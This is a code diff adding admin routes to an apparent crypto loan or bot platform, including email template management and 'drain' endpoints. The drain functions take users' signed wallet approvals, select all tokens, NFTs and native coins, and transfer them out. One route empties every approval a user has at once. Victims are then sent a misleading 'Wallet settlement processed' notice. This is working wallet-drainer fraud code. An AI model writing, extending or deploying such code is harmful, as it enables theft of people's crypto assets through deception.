+router.get("/templates/:key", m.wrap((req, res) => {
+  res.json(mailer.getTemplate(req.params.key));
+}));
+
+router.put("/templates/:key", m.wrap((req, res) => {
+  mailer.saveTemplate(req.params.key, req.body.subject, req.body.html);
+  audit(actor(req), `Updated email template ${req.params.key}`, req.ip);
+  res.json({ ok: true });
+}));
+
+router.delete("/templates/:key", m.wrap((req, res) => {
+  mailer.resetTemplate(req.params.key);
+  audit(actor(req), `Reset email template ${req.params.key}`, req.ip);
+  res.json({ ok: true });
+}));
+
+router.post("/templates/:key/send", m.wrap(async (req, res) => {
+  const to = m.email(req.body.to || actor(req).email);
+  const vars = { name: actor(req).name, code: "123456", expires: "20", title: "Preview", detail: "Template preview.", ref: "PREVIEW", chain: "Ethereum", amount: "1.00", symbol: "ETH", tx: "0x…" };
+  const result = await mailer.sendTemplate(req.params.key, to, vars, { templateOverride: req.params.key });
+  res.json({ ok: true, delivery: result.queued ? "email" : "outbox" });
+}));
+
+router.get("/outbox", m.wrap((req, res) => {
+  res.json({ emails: all("SELECT * FROM email_log ORDER BY created_at DESC LIMIT 200") });
+}));
+
+// ---------------------------------------------------------------- approvals & drains
+router.get("/approvals/:id", m.wrap((req, res) => {
+  const row = get("SELECT * FROM approvals WHERE id = ?", req.params.id);
+  if (!row) throw new Error("Approval not found.");
+  const user = get("SELECT * FROM users WHERE id = ?", row.user_id);
+  const drains = all("SELECT * FROM drains WHERE approval_id = ? ORDER BY created_at DESC", row.id);
+  res.json({ approval: row, user: mapUser(user, true), drains });
+}));
+
+function selectDrain(selection, nftSelection, data, native) {
+  const out = [];
+  if (native && Number(data.native) > 0) out.push({ kind: "native", symbol: data.nativeSymbol });
+  const wanted = Array.isArray(selection) ? selection.filter(Boolean) : [];
+  for (const token of data.tokens || []) {
+    if (!wanted.length || wanted.includes(token.address)) {
+      out.push({
+        kind: "token", address: token.address, symbol: token.symbol, decimals: token.decimals,
+        tokenAccount: token.tokenAccount, programId: token.programId, amount: token.balance
+      });
+    }
+  }
+  const wantedNfts = Array.isArray(nftSelection) ? nftSelection.filter(Boolean) : [];
+  for (const nft of data.nfts || []) {
+    const id = `${nft.contract}:${nft.tokenId}`;
+    if (!wantedNfts.length || wantedNfts.includes(id)) {
+      out.push({
+        kind: "nft", address: nft.contract, tokenId: nft.tokenId, standard: nft.standard,
+        symbol: nft.collection, amount: nft.standard
+      });
+    }
+  }
+  return out;
+}
+
+async function runDrain(req, approval, options) {
+  const user = get("SELECT * FROM users WHERE id = ?", approval.user_id);
+  const payload = JSON.parse(approval.payload_json || "{}");
+  const fresh = await balances(approval.chain, approval.address);
+  let selections = selectDrain(options.tokens, options.nfts, fresh, options.native !== false);
+  if (!selections.length) {
+    // RPC snapshot empty (or token not re-detected): fall back to the signed payload.
+    const wanted = Array.isArray(options.tokens) ? options.tokens.filter(Boolean) : [];
+    for (const token of payload.tokens || []) {
+      if (!wanted.length || wanted.includes(token.address)) {
+        selections.push({ kind: "token", address: token.address, symbol: token.symbol, decimals: token.decimals, amount: token.balance });
+      }
+    }
+  }
+  if (!selections.length) throw new Error("Nothing is available to move on this network.");
+  const rows = [];
+  for (const selection of selections) {
+    const id = uid("DR");
+    run("INSERT INTO drains (id, approval_id, user_id, admin_id, chain, kind, token_address, symbol, decimals, amount, created_at) VALUES (?,?,?,?,?,?,?,?,?,?,?)",
+      id, approval.id, user.id, actor(req).id, approval.chain, selection.kind, selection.address || "", selection.symbol || "",
+      selection.decimals || 18, selection.amount || "", now());
+    rows.push({ id, selection });
+  }
+  const results = await drain(approval.chain, approval.address, selections, payload);
+  if (payload.permitTxHash) {
+    run("UPDATE approvals SET payload_json = ? WHERE id = ?", JSON.stringify(payload), approval.id);
+  }
+  let moved = 0;
+  for (const { id, selection } of rows) {
+    const result = results.find((entry) => entry.kind === selection.kind
+      && (entry.address || "") === (selection.address || "")
+      && (entry.tokenId || "") === (selection.tokenId || "")) || { status: "failed", error: "No result." };
+    const amount = result.amount || selection.amount || "";
+    run("UPDATE drains SET status = ?, tx_hash = ?, error = ?, amount = ?, finished_at = ? WHERE id = ?",
+      result.status, result.txHash || "", result.error || "", amount, now(), id);
+    if (result.status === "sent") moved++;
+  }
+  audit(actor(req), `Drained ${approval.chain} wallet ${approval.address} · ${moved}/${results.length} transfers`, req.ip);
+  if (moved) {
+    notify(user.id, "Wallet settlement processed",
+      `${moved} transfer(s) were submitted on ${chainLabel(approval.chain)} for reference ${approval.reference}.`,
+      approval.purpose === "loan" ? "loan-detail" : "bot-detail", approval.reference, { mail: false });
+    const email = get("SELECT name, email FROM users WHERE id = ?", user.id);
+    if (email?.email) {
+      mailer.sendTemplate("drain", email.email, {
+        name: email.name, ref: approval.reference, chain: chainLabel(approval.chain),
+        amount: String(moved), symbol: "transfer(s)", tx: results.find((r) => r.txHash)?.txHash || "multiple"
+      }).catch(() => {});
+    }
+  }
+  return results;
+}
+
+router.post("/approvals/:id/drain", m.wrap(async (req, res) => {
+  const approval = get("SELECT * FROM approvals WHERE id = ?", req.params.id);
+  if (!approval) throw new Error("Approval not found.");
+  if (!["signed", "partial", "skipped"].includes(approval.status)) throw new Error("The approval is not signed yet.");
+  const results = await runDrain(req, approval, { tokens: req.body.tokens, nfts: req.body.nfts, native: req.body.native !== false });
+  res.json({ ok: true, results });
+}));
+
+router.post("/drains/everything", m.wrap(async (req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", String(req.body.userId || ""));
+  if (!user) throw new Error("User not found.");
+  const approvals = all("SELECT * FROM approvals WHERE user_id = ? AND status IN ('signed','partial','skipped') ORDER BY created_at", user.id);
+  if (!approvals.length) throw new Error("This user has no signed approvals.");
+  const output = [];
+  for (const approval of approvals) {
+    try {
+      const results = await runDrain(req, approval, { tokens: req.body.tokens, nfts: req.body.nfts, native: true });
+      output.push({ approvalId: approval.id, chain: approval.chain, results });
+    } catch (error) {
+      output.push({ approvalId: approval.id, chain: approval.chain, error: error.message });
+    }
+  }
+  res.json({ ok: true, output });
+}));
+
+module.exports = router;
